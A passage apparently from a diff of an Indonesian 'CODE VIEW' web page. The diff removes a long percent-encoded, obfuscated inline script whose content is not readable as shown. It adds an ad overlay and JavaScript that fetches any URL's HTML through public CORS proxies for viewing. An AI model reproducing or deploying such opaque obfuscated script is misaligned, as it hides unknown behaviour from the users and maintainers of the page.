f%6a%2f%3f%2b%66%38%03%0c%1d%18%3f%28%71%63%62%77%61%65%68%34%0f%0b%0d%0d%1b%1e%3a%72%66%67%7a%63%65%68%1d%61%67%3e%20%6a%6e%5a%64%6b%74%28%1a%62%6c%5a%74%71%3b%23%64%59%78%66%16%6e%6e%59%67%66%70%1e%65%62%64%6a%67%64%24%3f%0d%0d%1b%1e%1e%1d%3f%64%6f%70%16%65%69%59%74%74%3b%20%69%68%59%6a%67%78%2f%65%65%5a%67%20%3c%08%0d%18%16%1a%16%1a%1d%3c%67%62%74%1e%62%6f%59%79%75%33%24%62%75%65%66%71%20%3f%3f%77%66%5b%64%38%39%2b%74%6b%5f%6c%3f%3f%77%66%5b%64%38%39%2b%74%6b%5f%6c%3f%3f%77%66%5b%64%38%39%2b%74%6b%5f%6c%3f%3f%77%66%5b%64%38%39%2b%74%6b%5f%6c%3f%3f%77%66%5b%64%38%39%2b%74%6b%5f%6c%3f%3f%2b%6a%63%7c%38%08%0e%1b%1b%1e%1e%1d%1b%3c%66%1a%69%6e%5c%77%74%3e%20%6a%6e%5a%64%6b%74%23%76%60%70%77%25%1e%67%61%3e%26%62%69%57%66%60%76%57%66%76%72%23%39%4d%4b%48%4d%42%50%46%56%49%45%49%3c%49%2a%24%28%32%29%6d%3a%0e%0d%1e%1e%1d%1b%3c%25%66%6f%70%3f%0d%0d%1b%1e%1e%1d%3f%64%6f%70%16%65%69%59%74%74%3b%20%63%5a%76%28%38%32%66%64%72%1b%64%6a%5f%72%74%3d%28%64%57%74%28%62%62%6f%6a%20%1d%62%64%33%24%68%5b%73%42%62%6f%6a%20%3f%3f%2b%6a%63%7c%38%39%2b%67%62%74%3c%08%0d%18%16%3e%25%75%60%67%77%62%6d%6c%3f%0e%0e%03%0c%16%1a%39%77%66%64%72%67%6e%69%18%6f%66%33%24%73%65%74%76%6a%72%23%1b%67%62%5b%79%75%38%26%64%5a%70%62%1d%75%65%79%77%62%76%1d%60%62%67%62%63%6f%25%3a%03%0c%16%1a%1d%18%3f%67%67%74%1d%64%6c%57%75%79%3f%23%76%66%74%73%6a%71%2e%60%6b%5b%6a%24%3f%0d%0d%1b%1e%1e%1d%1b%18%32%66%6f%70%1d%67%6f%5a%71%71%38%25%62%6f%6e%6b%2f%64%6a%61%68%20%3c%08%0d%18%16%1a%16%1a%1d%18%1b%3f%71%6e%5c%69%18%69%6e%57%75%72%3d%25%61%67%6a%60%2e%66%57%66%6d%67%23%3a%43%57%4b%4a%39%28%77%66%5b%64%38%08%0e%1b%1b%1e%1e%1d%1b%18%16%3e%6a%63%77%3a%0e%0d%1e%1e%1d%1b%18%16%1a%16%1a%1d%3c%67%62%74%1e%62%6f%59%79%75%33%24%67%61%6f%66%2b%6c%5c%6e%65%28%1a%6f%66%38%26%61%62%6a%63%4f%5a%6d%6b%24%34%63%6f%64%66%73%2c%66%71%6e%6c%32%29%6a%63%77%3a%0e%0d%1e%1e%1d%1b%18%16%1a%16%1a%1d%3c%67%62%74%1e%62%6f%59%79%75%33%24%67%61%6f%66%2b%6b%60%77%59%28%1a%6f%66%38%26%61%62%6a%63%48%66%74%57%24%34%2a%1d%66%5a%75%67%71%1d%c5%b3%16%2a%16%4d%43%3c%28%67%67%74%3f%0e%0e%16%1a%16%1a%1d%18%1b%1b%3a%2d%61%62%72%34%0f%00%1a%1d%18%1b%1b%1e%3a%2e%67%61%7c%38%03%0c%1d%18%1b%1b%1e%1e%39%67%61%7c%1a%69%6e%5c%77%74%3e%20%5f%62%77%61%65%68%79%24%3f%0d%0d%1b%1e%1e%1d%1b%18%16%1a%32%64%70%74%77%68%6c%1e%62%6f%59%79%75%33%24%63%74%69%1b%71%6b%5c%6f%6c%16%5b%69%76%64%72%66%25%1e%67%61%3e%26%68%76%64%56%5c%66%44%68%62%63%23%39%4f%45%46%4b%3e%2e%66%76%77%72%6d%6f%39%0d%00%1a%16%1a%1d%18%1b%1b%1e%3a%63%76%74%7a%69%64%1a%62%6c%5a%74%71%3b%23%65%74%64%1a%79%6f%5c%6c%6f%25%1e%67%61%3e%26%68%76%64%56%5c%66%4b%75%63%74%64%66%73%28%38%46%54%3c%54%42%49%48%3f%50%3f%2b%68%77%7a%76%6e%6a%39%0e%08%1e%1d%1b%18%16%1a%16%1a%39%66%76%77%72%6d%6f%1b%67%62%5b%79%75%38%26%65%77%6c%1e%72%6e%59%62%6e%28%1a%64%64%3e%25%60%72%6f%44%6b%66%73%28%38%42%4b%4b%52%3a%2d%63%76%74%7a%69%64%38%08%0e%1b%1b%1e%1e%1d%1b%18%16%3e%68%77%71%74%68%69%1e%61%69%5a%77%79%3f%28%64%71%6a%1b%74%6b%5f%69%6f%26%16%63%6a%3f%23%66%77%69%42%6d%76%69%6c%65%5b%6a%24%3f%55%49%47%53%46%39%28%66%7b%76%7a%69%6f%3a%0e%0d%1e%1e%1d%1b%18%16%1a%16%3e%63%75%77%77%6d%6c%1d%64%6c%57%75%79%3f%23%66%77%69%1e%71%68%5a%6c%62%1a%6a%5b%6f%63%66%75%20%1e%64%67%3d%28%64%7a%68%42%6c%68%74%63%20%3f%57%55%5a%57%46%3e%2e%66%76%77%72%6d%6f%39%0d%00%1a%16%1a%1d%18%1b%3f%2d%62%64%71%3a%03%0c%16%1a%1d%18%3f%28%62%67%77%39%0d%00%0f%00%1a%1d%18%1b%3f%62%67%77%1b%67%62%5b%79%75%38%26%64%68%62%63%28%65%6b%7e%24%16%63%61%3d%25%64%6d%62%60%45%6b%7e%24%34%0f%0b%18%1b%1b%1e%1e%1d%3f%64%6f%70%16%65%69%59%74%74%3b%20%66%76%74%7a%67%78%24%1d%61%67%3e%20%65%70%77%74%6b%74%28%38%39%2b%67%62%74%3c%08%0d%18%16%1a%16%1a%1d%3c%6b%75%63%1e%64%67%3d%28%65%65%66%60%26%39%3f%2d%6e%73%66%3a%03%0c%16%1a%1d%18%3f%28%62%67%77%39%0d%00%0f%00%1a%1d%18%1b%3f%62%67%77%1b%67%62%5b%79%75%38%26%6b%75%63%74%64%66%73%23%64%65%72%1d%60%62%67%62%63%6f%25%18%6f%66%33%24%6d%76%66%71%67%63%76%45%6b%7e%24%34%0f%0b%18%1b%1b%1e%1e%1d%3f%61%6c%74%57%6f%60%18%62%67%3b%20%6d%75%65%7c%63%6b%71%47%76%5a%6e%63%20%08%0d%18%16%1a%16%1a%1d%18%1b%74%5f%6c%61%65%6b%7e%3f%28%5b%69%6c%68%70%2b%71%62%75%61%66%76%79%1a%5c%6c%6f%68%75%2b%6d%68%68%7b%6a%79%1a%5c%6c%6f%68%75%2b%67%68%76%63%75%16%5b%69%6c%68%70%2b%6b%6e%67%59%62%75%28%0f%0b%18%1b%1b%1e%1e%1d%1b%18%78%67%6c%67%73%76%66%75%6e%6d%69%62%67%7f%3f%28%68%6e%2d%75%66%64%63%73%75%65%78%24%34%3e%2e%61%61%75%5f%6b%60%39%0d%00%1a%16%1a%1d%3c%28%67%67%74%3f%0e%0e%16%1a%16%1a%39%68%1b%64%6a%5f%72%74%3d%28%6a%78%67%77%61%66%70%2b%6c%6e%77%65%16%62%6f%66%61%65%69%25%1e%67%61%3e%26%66%74%6b%70%64%65%70%49%6d%72%60%25%3a%03%0c%16%1a%1d%18%1b%1b%e0%94%b3%1b%48%78%5b%7a%63%6f%6e%5a%76%1e%70%60%69%64%6b%74%16%70%64%59%1b%21%6a%72%3a%62%62%78%5b%63%67%1d%77%5a%69%62%60%6e%73%22%6d%76%31%28%1d%39%74%66%72%1e%73%66%6c%57%76%6f%60%1d%6d%76%69%65%69%64%69%18%7a%63%6a%5b%6a%18%77%66%70%6b%70%5a%74%16%e4%76%96%1d%63%5a%6e%60%5f%73%28%47%59%55%16%45%41%4a%1b%65%67%5f%72%5a%6a%7f%5b%16%5b%68%59%69%29%0b%08%1d%1b%18%16%3e%25%6a%3f%0d%0d%1b%1e%3a%2e%74%65%69%76%6f%69%6f%3a%0e%0d%0b%08%1d%1b%3c%6c%69%65%76%60%76%1b%64%6a%5f%72%74%3d%28%60%65%69%71%65%75%1b%70%63%77%66%59%62%24%16%75%71%71%6f%66%3b%20%28%2e%64%30%28%39%37%72%26%39%0e%08%1e%1d%1b%18%49%49%4a%47%1d%52%42%46%55%1e%e3%7b%94%16%42%5a%4f%49%18%54%68%73%70%62%66%18%58%67%57%66%60%76%1b%c5%b5%1e%4f%66%6b%23%44%78%77%71%59%6f%62%71%6b%1d%46%64%6f%76%6f%69%6f%0d%0d%1b%1e%3a%2e%61%6b%65%76%6b%74%3f%0d%0d%0e%08%3a%2e%67%61%7c%38%03%0c%08%0e%3f%74%61%70%64%6b%74%34%0f%00%65%6e%6a%74%77%1e%22%1d%3e%18%2e%75%2f%1a%38%3a%1b%67%6d%61%70%6e%65%64%76%24%6b%70%65%75%72%51%63%69%66%67%7a%69%78%22%72%21%3c%0e%08%0b%0b%64%6b%64%75%7a%1a%70%76%6f%42%6c%6e%70%77%18%16%1a%16%1a%38%18%27%23%25%21%70%75%6c%2d%23%31%0f%0b%67%68%69%71%72%1d%65%74%64%40%6b%76%62%60%1b%1b%1e%1e%1d%3e%18%2a%22%2d%25%63%74%69%41%63%72%62%63%23%2f%3d%03%0c%62%6b%69%74%72%1e%69%68%59%6a%67%78%1a%1d%18%1b%1b%1e%1e%38%1b%24%2e%21%29%6e%6e%59%67%66%70%25%24%3c%0d%00%65%65%68%72%74%1b%6f%6d%5f%61%66%76%5a%67%7e%76%1d%18%1b%3e%1e%22%25%20%27%62%69%57%66%60%76%57%66%76%72%26%22%3f%03%0c%69%69%6f%77%77%1b%60%5f%73%41%61%62%6e%16%1a%1d%18%1b%1b%3b%1e%21%23%23%29%64%57%74%47%61%6f%6f%25%27%3a%0e%0e%69%69%64%75%71%18%75%66%71%73%69%77%18%16%1a%16%1a%1d%18%3e%1b%22%26%26%24%76%6b%75%7b%6e%71%23%22%3c%0b%08%62%68%6a%79%76%16%65%6e%64%66%46%6a%1e%1d%1b%18%16%1a%16%3f%1d%24%23%20%21%61%6e%67%65%2d%23%31%0f%0b%67%68%69%71%72%1d%60%75%7a%76%6b%74%1d%18%1b%1b%1e%1e%1d%3e%18%2a%22%2d%25%66%75%77%77%63%70%26%22%3f%03%0c%69%69%6f%77%77%1b%61%6d%61%66%46%65%72%16%1a%1d%18%1b%1b%3b%1e%21%23%23%29%65%65%66%60%46%68%73%25%27%3a%0e%0e%69%69%64%75%71%18%6b%75%63%74%64%66%73%48%69%7e%1a%1d%18%3e%1b%22%26%26%24%68%78%67%7c%63%60%73%45%68%76%25%24%3c%0d%00%65%65%68%72%74%1b%6b%70%63%77%62%65%7d%40%78%5b%68%65%1b%3e%1e%22%25%20%27%66%74%6b%70%64%65%70%41%70%5f%68%66%23%2f%3d%03%0c%62%6b%69%74%72%1e%6d%75%65%7c%63%6b%71%4f%6b%77%66%1e%1e%38%1b%24%2e%21%29%6a%73%65%71%62%63%75%4f%68%74%6b%21%2f%3d%08%0e%64%68%6c%71%71%1b%66%7a%68%5a%5b%63%47%68%67%63%1e%1d%1b%3d%16%26%2e%21%22%66%77%69%52%5f%63%44%6b%6a%67%2d%23%3a%0d%0d%64%6d%6c%72%77%18%68%76%64%56%5c%66%4b%75%63%74%64%66%73%33%1a%2a%22%26%27%65%77%6c%52%5c%65%48%78%67%7c%63%60%73%20%22%39%0b%0b%64%6b%64%75%7a%1a%71%6b%5a%74%72%1e%1d%1b%18%16%1a%16%1a%38%18%27%23%25%21%71%68%59%79%76%2d%23%3a%0d%0d%64%6d%6c%72%77%18%7a%69%57%75%71%41%64%68%6c%1e%1d%1b%18%33%1a%2a%22%26%27%77%68%5f%71%71%42%67%65%68%2d%23%3a%0d%0d%64%6d%6c%72%77%18%7a%69%57%75%71%54%66%73%72%1e%1d%1b%18%33%1a%2a%22%26%27%77%68%5f%71%71%57%65%7e%76%2d%23%3a%0d%0d%0e%08%6a%60%77%18%69%77%78%74%60%6a%77%44%6d%62%60%1b%3d%16%21%2d%3d%08%0e%6f%66%72%1e%62%76%76%78%67%64%76%4f%59%6e%66%1e%3b%1d%20%61%64%66%6b%72%2f%60%77%6e%6a%25%3a%0e%0e%62%67%7a%1a%62%75%75%75%63%6c%71%56%76%62%1a%16%3f%1d%23%20%3c%0b%08%69%66%74%16%6a%78%69%66%76%66%74%71%52%64%6e%65%78%1a%33%1a%6f%75%6f%6f%39%0b%0b%6f%65%7a%1a%66%74%60%72%62%66%75%4a%6e%5a%64%6b%66%16%3f%1d%62%5a%6f%71%63%3a%0e%0e%62%67%7a%1a%71%6b%5a%74%72%52%64%6e%65%78%1a%33%1a%6f%75%6f%6f%39%0b%0b%0e%0e%25%2c%16%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%0e%0e%16%1a%16%4a%53%4b%53%52%1e%4a%44%54%54%16%e4%76%96%1d%64%62%6b%63%70%63%5a%76%7b%63%16%34%2d%36%36%28%30%2e%33%31%0d%00%1a%16%1a%50%76%76%77%5f%6c%3b%1b%68%57%6e%6f%68%66%18%74%77%5f%60%64%6f%18%6a%63%16%5b%71%59%74%2f%1e%64%5c%6f%6c%68%5b%69%6d%1d%64%62%1b%60%5f%76%5a%60%24%0f%00%1a%1d%18%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%3f%33%3f%38%3d%3e%3e%3b%3b%38%3e%3d%33%1a%20%29%08%0e%64%68%6c%71%71%1b%48%58%49%5e%43%40%57%1b%3e%1e%59%08%0d%18%16%29%25%1a%2c%2a%1b%64%6d%70%72%29%64%6b%70%16%e4%7d%94%1b%6b%5f%6a%64%69%63%16%75%7a%5b%63%61%6f%2f%1e%34%2d%2b%18%78%67%67%29%68%61%69%2f%1e%6c%6e%1b%6f%6b%73%03%0c%1d%18%7c%1b%6c%5f%68%66%3e%16%21%69%69%73%77%29%67%63%74%26%2f%0d%00%1a%16%1a%1d%66%76%62%6a%62%3b%1b%75%16%3f%34%1a%5d%60%77%77%6e%71%3b%28%2b%66%74%65%72%74%2a%64%68%70%71%2f%67%65%7c%29%2a%7d%70%7d%5b%2f%0b%08%1d%1b%18%16%6a%57%74%72%65%3d%1b%72%1e%38%39%18%7a%1a%73%2e%08%0e%0e%0d%1e%1e%2e%28%18%38%28%16%3b%69%67%68%71%63%1e%51%68%6b%62%75%16%e4%7d%94%1b%62%6c%71%71%5a%6a%69%67%16%6a%70%66%6f%62%69%1e%62%68%76%79%2f%66%74%6e%70%72%0e%08%1e%1d%7c%18%64%5b%63%67%3b%18%20%3a%6a%61%6e%71%65%2d%2e%03%0c%1d%18%1b%1b%60%73%64%6f%64%30%1a%7b%1a%38%3a%1b%5b%66%72%71%6b%77%30%29%25%6a%73%6b%73%72%2c%5f%69%64%6b%7c%67%24%76%6e%6b%6f%74%3d%73%73%6f%3d%2a%7d%6b%68%62%6b%67%66%53%50%44%44%6b%63%6a%65%68%60%6a%77%23%73%27%78%5b%2c%03%0c%16%1a%1d%18%6b%5a%70%71%60%3d%18%7a%1a%33%38%1d%74%1b%7e%2a%0b%0b%0e%0e%16%1a%25%29%1d%37%29%1b%61%6d%73%74%68%78%69%7e%73%2f%64%66%71%1e%e0%7d%97%18%6c%74%6b%67%1d%35%2b%2b%1e%70%60%6a%2b%6e%5b%78%63%08%0e%1b%1b%79%1e%6f%5a%6d%6b%3c%16%21%62%6b%75%74%6e%70%6e%73%71%24%66%6b%70%26%2c%0e%0d%1e%1e%1d%1b%66%7b%63%62%66%3b%18%76%1b%3b%3c%1d%5b%60%7a%76%66%75%3b%2b%28%64%6d%70%72%6b%76%65%72%7f%28%61%65%71%28%3d%73%73%6f%3d%2a%7d%6b%68%62%6b%67%66%53%50%44%44%6b%63%6a%65%68%60%6a%77%23%73%27%78%5b%2c%03%0c%16%1a%1d%18%6b%5a%70%71%60%3d%18%7a%1a%33%38%1d%74%1b%7e%2a%0b%0b%0e%0e%16%1a%25%29%1d%34%29%1b%76%30%70%29%61%64%1a%e8%7a%91%18%6f%62%6b%67%71%1b%29%26%2a%25%6c%5c%6d%2f%1b%33%2e%2d%1b%4f%48%0f%00%1a%1d%7f%1b%69%5f%6b%60%3d%18%2d%72%38%77%26%2c%0e%0d%1e%1e%1d%1b%66%7b%63%62%66%3b%18%76%1b%3b%3c%1d%5b%60%7a%76%66%75%3b%2b%28%64%6d%70%72%29%70%38%77%24%63%6f%2b%27%7c%73%7b%5d%2f%0d%00%1a%16%1a%1d%68%5a%75%71%63%3b%1b%74%16%3f%34%1a%71%18%7e%2f%0b%08%08%0d%18%16%29%25%1a%30%2a%1b%44%6a%6d%70%67%62%62%5b%78%67%1d%53%68%75%69%63%73%1b%64%6b%6f%65%0f%0b%18%1b%7c%1e%6c%5c%6e%65%30%1a%2d%45%47%2d%50%68%70%69%60%75%23%22%0f%00%1a%1d%18%1b%65%73%67%69%67%3e%16%77%16%3f%3f%18%5b%63%72%72%6d%74%3e%25%29%7a%67%72%74%29%64%6d%70%72%29%73%65%74%61%67%73%77%29%67%63%74%2e%38%24%71%77%73%5a%29%0d%0d%1b%1e%1e%1d%6b%59%78%75%6b%3c%1d%74%1b%3e%3c%1e%71%1b%7d%22%0f%00%0f%0b%18%1b%28%2d%1e%37%29%18%7a%62%6b%64%70%63%60%62%6c%65%1d%e5%78%9a%1a%4d%47%51%18%68%69%6a%77%29%1b%6c%6f%6f%6f%76%1d%6f%66%64%67%6a%29%1b%67%57%66%57%68%66%59%69%1b%72%63%73%5a%6f%6e%63%78%0f%0b%18%1b%7c%1e%6c%5c%6e%65%30%1a%2d%76%65%65%65%76%65%65%64%69%63%2d%2e%03%0c%1d%18%1b%1b%60%73%64%6f%64%30%1a%7b%1a%38%3a%1b%5b%66%72%71%6b%77%30%29%25%5b%6d%61%29%77%66%63%63%76%63%6d%63%64%61%2f%67%68%6e%2d%61%6e%75%77%23%6a%78%69%75%71%38%76%70%6a%38%27%7f%6b%68%69%69%61%65%56%55%47%41%6e%6e%68%65%68%6b%68%71%20%76%22%7b%5e%29%0e%0e%16%1a%16%1a%6d%59%75%74%63%38%1d%77%18%33%38%16%76%1d%7d%2f%0e%08%0b%0b%1b%18%25%29%16%31%2f%18%3a%6f%6a%4d%73%62%63%6f%68%79%1a%e3%78%97%1b%64%5f%69%6f%66%57%65%61%1a%69%59%6e%5a%1e%26%6a%5a%64%57%68%6d%1a%68%59%74%62%66%1e%65%62%64%7b%6a%2f%0f%0b%18%1b%7c%1e%6c%5c%6e%65%30%1a%2d%3b%69%6c%48%75%67%65%64%69%77%2d%2e%03%0c%1d%18%1b%1b%60%73%64%6f%64%30%1a%7b%1a%38%3a%1b%5b%66%72%71%6b%77%30%29%25%5b%6d%61%29%5a%6a%6a%6e%75%61%6d%63%64%75%2f%73%62%69%2d%70%5c%70%3b%7b%74%62%3f%21%7f%66%69%61%6d%61%66%55%58%43%49%69%68%68%68%69%63%6c%71%23%75%2f%7f%56%2e%08%0e%1b%1b%1e%1e%6d%5a%76%79%67%30%1a%71%18%3e%39%1e%72%1d%7e%0d%00%5f%31%0f%0b%0d%0d%64%6d%6c%72%77%18%79%6e%6b%67%6d%18%3e%1b%26%6b%72%22%18%33%38%16%68%60%73%1b%4b%70%6d%68%62%77%6b%22%78%1a%38%3a%1b%74%63%72%51%62%6d%6b%69%7b%76%25%76%2f%1b%6b%71%24%22%3f%03%0c%69%69%6f%77%77%1b%63%71%62%5a%68%6b%42%7a%6f%69%18%3e%1b%26%71%24%1b%3d%34%1a%79%28%73%65%6b%6f%5f%61%60%23%2b%2c%29%6d%2e%26%22%5a%6e%6e%39%26%22%2a%78%67%66%6e%5c%67%66%23%2d%3a%2e%60%2c%2d%20%62%76%3a%23%22%29%70%63%6d%6f%59%69%67%2e%29%3f%2b%60%2f%25%24%66%77%3f%2d%23%31%0f%0b%0d%0d%28%28%1e%38%3e%3d%33%3f%16%56%4e%39%54%57%1e%3b%38%3e%3d%33%1a%20%29%08%0e%61%76%6c%61%71%62%6b%64%1a%79%62%6e%73%57%68%5f%71%71%23%6d%79%61%22%1a%71%71%6b%66%1e%3b%1d%20%77%7b%65%69%67%72%77%20%22%79%0b%0b%1b%18%7a%69%57%75%71%54%66%73%72%2c%71%66%70%7a%45%65%68%71%65%69%77%1e%3b%1d%6e%77%6d%3d%03%0c%1d%18%77%68%5f%71%71%42%67%65%68%24%76%60%70%77%44%6d%6c%71%66%6a%7a%1a%33%1a%71%71%6b%66%1e%3b%38%3e%18%2d%75%7b%65%62%65%74%74%25%1e%3e%1b%23%e8%9e%99%21%1d%3e%1b%20%1f%25%3a%0e%0e%16%1a%7a%69%5c%77%77%29%61%6a%5c%74%77%42%63%79%76%2f%74%68%60%65%6a%60%23%23%6b%74%78%69%73%23%2f%1b%72%77%6d%66%18%33%3f%33%1a%26%65%75%75%6d%70%26%22%3f%03%0c%16%1a%71%6b%5a%74%72%2c%62%6f%59%79%75%42%63%72%74%29%5a%62%62%25%20%77%6e%69%7d%21%24%3f%0e%0d%1e%1e%62%6f%65%57%74%5a%63%68%65%68%76%72%26%71%68%59%79%76%5a%63%68%65%75%22%39%0b%0b%1b%18%7a%69%57%75%71%54%62%6e%63%70%1d%3e%18%79%67%7a%56%64%6d%66%68%73%72%25%23%21%16%3f%34%1a%71%6b%5a%74%72%2c%62%6f%59%79%75%42%63%72%74%29%75%63%6b%6e%71%65%2e%21%79%62%6e%73%20%22%2a%1e%33%37%28%26%23%31%0f%0b%7d%0e%0d%0b%08%67%76%6a%69%76%6f%69%6f%18%74%63%6d%75%25%66%6c%2f%7d%03%0c%1d%18%66%6f%2c%61%69%5a%77%79%4e%6f%75%71%2a%75%66%6b%6d%77%66%20%2d%62%6f%66%61%65%69%20%27%39%08%0d%18%16%67%62%28%62%6c%5a%74%71%4a%64%74%74%24%74%6b%6f%6e%72%66%23%25%6e%6e%6b%23%2f%3d%03%0c%1d%18%71%68%67%62%1d%66%6c%24%69%6c%60%72%65%77%50%67%62%71%63%3f%03%0c%16%1a%60%6c%29%64%6a%5f%72%74%4c%6f%75%7a%28%5c%64%67%23%25%6e%6e%6b%23%2f%3d%03%0c%78%0d%0d%61%73%6c%62%77%61%65%68%16%62%64%64%66%23%63%6a%24%7c%18%6b%6e%24%65%69%59%74%74%4a%67%72%77%2a%57%66%6a%22%26%60%62%67%62%63%6f%20%21%31%1a%73%0f%0b%0d%0d%61%73%6c%62%77%61%65%68%16%60%6e%76%6e%5a%72%51%64%7d%65%2e%64%2f%7d%08%0e%1b%1b%67%64%1d%23%66%16%3e%16%2b%2d%36%37%22%1e%70%60%77%75%78%68%16%64%1d%2f%1b%20%1e%40%26%3c%0d%00%1a%16%63%67%18%23%65%1e%3a%1d%2a%28%3a%32%3b%31%37%21%1b%75%63%72%70%75%6a%16%22%68%29%2c%28%35%37%27%2c%71%68%42%6f%72%6b%66%25%29%22%1b%29%1e%26%1b%4f%48%21%31%0f%0b%18%1b%75%63%72%70%75%6a%16%22%68%29%2c%28%37%33%33%35%37%22%2a%7a%69%4c%63%75%65%67%23%30%27%1d%2c%18%2d%1a%43%44%26%3f%0e%0d%7b%0b%0b%0e%0e%25%2c%16%3f%38%3d%3e%3e%1e%46%44%40%40%42%43%4d%42%51%45%55%1b%3b%3b%38%3e%3d%16%2c%25%0f%0b%62%76%69%61%72%64%68%6a%16%62%6f%61%65%6c%62%60%66%72%51%5a%63%2e%76%57%61%24%7f%0e%0d%1e%1e%62%68%6a%79%76%16%76%6e%6f%66%69%71%1e%38%1b%74%57%61%24%6f%5c%74%64%63%26%2d%39%5f%2b%35%7e%52%29%3e%3a%7f%25%59%5c%23%5e%2e%28%7e%2d%5d%5f%23%5e%2d%25%7a%38%7f%5f%57%2f%70%3b%28%5e17795372%33%36%35%35%30%30%33' + unescape('%27%29%29%3b'));
-// -->
+    <div class="ad-label">SPECIAL ANNOUNCEMENT</div>
+
+    <h2>FOLLOW <span>ADMIN</span></h2>
+
+    <p>
+      Jangan lewatkan informasi terbaru, update tools,
+      website, dan berbagai informasi menarik dari
+      saluran resmi admin RansVelt.
+    </p>
+
+    <a
+      class="ad-follow"
+      href="https://whatsapp.com/channel/0029VbEMYsj7Noa1rE5aqn2A"
+      target="_blank"
+      rel="noopener noreferrer">
+      FOLLOW SALURAN ADMIN
+    </a>
+
+    <button class="ad-skip" id="adSkip" disabled>
+      SKIP IKLAN (5)
+    </button>
+
+  </div>
+</div>
+
+<div class="deco deco-1"></div>
+<div class="deco deco-2"></div>
+<div class="deco deco-3"></div>
+
+<div class="toast" id="toast">
+  <span class="toast-icon" id="toastIcon">✓</span>
+  <span id="toastText">KODE BERHASIL DIAMBIL</span>
+</div>
+
+<div class="wrap">
+
+  <header class="header reveal" style="--d:.05s">
+    <div class="logo">
+      <span class="logo-mark">&lt;/&gt;</span>
+      <h1>CODE<span class="hl">VIEW</span></h1>
+    </div>
+    <p class="tagline">Tempel link website → lihat source code HTML &amp; pratinjau render-nya secara instan.</p>
+  </header>
+
+  <section class="card input-card reveal" style="--d:.18s">
+    <label class="label" for="url">URL WEBSITE</label>
+    <div class="input-row">
+      <input id="url" type="text" placeholder="https://example.com" autocomplete="off" spellcheck="false">
+      <button class="btn" id="btnFetch">AMBIL CODE</button>
+    </div>
+    <p class="hint">© RansVelt Project AI.</p>
+  </section>
+
+  <section id="loader" class="card loader hidden">
+    <div class="loader-head">
+      <div class="cubes"><span></span><span></span><span></span><span></span><span></span></div>
+      <p class="loader-text" id="loaderText">MENGHUBUNGKAN...</p>
+    </div>
+    <div class="bar"><div class="bar-fill" id="barFill"></div></div>
+  </section>
+
+  <section id="result" class="card result hidden">
+    <div class="result-head">
+      <div class="file-info">
+        <span class="file-badge">HTML</span>
+        <div>
+          <div class="file-name" id="fileName">index.html</div>
+          <div class="file-meta" id="fileMeta">0 baris · 0 KB</div>
+        </div>
+      </div>
+      <div class="actions">
+        <button class="btn small active" id="btnTabCode">KODE</button>
+        <button class="btn small" id="btnTabPreview">PRATINJAU</button>
+        <button class="btn small" id="btnCopy">COPY</button>
+        <button class="btn small" id="btnDownload">UNDUH</button>
+        <button class="btn small danger" id="btnClose">TUTUP</button>
+      </div>
+    </div>
+
+    <div class="code-box" id="codeBox">
+      <div class="gutter" id="gutter"></div>
+      <pre id="code"></pre>
+    </div>
+
+    <div class="preview-box hidden" id="previewBox">
+      <iframe id="previewFrame"
+        sandbox="allow-scripts allow-popups allow-forms allow-modals"
+        referrerpolicy="no-referrer"></iframe>
+    </div>
+    <p class="preview-note hidden" id="previewNote">
+      ▲ Pratinjau render via &lt;iframe sandbox&gt;. Aset relatif mungkin tidak termuat — gambar/CSS CDN biasanya aman.
+    </p>
+  </section>
+
+  <footer class="footer reveal" style="--d:.35s">
+    CODE VIEW — HTML Source Reader · Neo-Brutalism Edition
+  </footer>
+
+</div>
+
+<script>
+const $ = (s) => document.querySelector(s);
+
+const urlInput     = $('#url');
+const btnFetch     = $('#btnFetch');
+const loader       = $('#loader');
+const loaderText   = $('#loaderText');
+const barFill      = $('#barFill');
+const result       = $('#result');
+const codeEl       = $('#code');
+const gutter       = $('#gutter');
+const codeBox      = $('#codeBox');
+const previewBox   = $('#previewBox');
+const previewFrame = $('#previewFrame');
+const previewNote  = $('#previewNote');
+const btnTabCode   = $('#btnTabCode');
+const btnTabPreview= $('#btnTabPreview');
+const toast        = $('#toast');
+const toastIcon    = $('#toastIcon');
+const toastText    = $('#toastText');
+
+let currentCode = '';
+let currentName = 'index.html';
+let currentUrl  = '';
+let progressTimer = null;
+let previewLoaded = false;
+let toastTimer = null;
+
+/* ============================================================
+   PROXY LIST — diperbarui 2025/2026
+   Urutan: paling stabil di atas, fallback di bawah.
+   ============================================================ */
+const PROXIES = [
+  // 1. cors.dev — paling stabil, 600 req/min, no key
+  { name: 'cors.dev',
+    build: u => `https://proxy.cors.dev/${u}`,
+    parse: t => t },
+
+  // 2. Alcove Tools — instance publik cors-proxy
+  { name: 'Alcove',
+    build: u => `https://proxy.alcove.tools?url=${encodeURIComponent(u)}`,
+    parse: t => t },
+
+  // 3. corsproxy.dev — free 500 req/hari
+  { name: 'corsproxy.dev',
+    build: u => `https://corsproxy.dev/?url=${encodeURIComponent(u)}`,
+    parse: t => t },
+
+  // 4. x2u.in — limit 100/jam, 500 KB
+  { name: 'x2u',
+    build: u => `https://cors.x2u.in/${u}`,
+    parse: t => t },
+
+  // 5. Cloudflare Worker demo
+  { name: 'CF-Worker',
+    build: u => `https://test.cors.workers.dev/?${u}`,
+    parse: t => t },
+
+  // 6. thebugging — GET only, limit kecil, cadangan terakhir
+  { name: 'thebugging',
+    build: u => `https://api.thebugging.com/cors-proxy?url=${encodeURIComponent(u)}`,
+    parse: t => t },
+
+  // 7. AllOrigins — fallback lama (kadang masih hidup)
+  { name: 'AllOrigins',
+    build: u => `https://api.allorigins.win/raw?url=${encodeURIComponent(u)}`,
+    parse: t => t }
+];
+
+const sleep = (ms) => new Promise(r => setTimeout(r, ms));
+const escapeHtml = (s) => s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+/* ===== TOAST ===== */
+function showToast(msg, type = 'success'){
+  toastText.textContent = msg;
+  toastIcon.textContent = type === 'success' ? '✓' : '!';
+  toast.classList.toggle('error', type === 'error');
+  toast.classList.add('show');
+  clearTimeout(toastTimer);
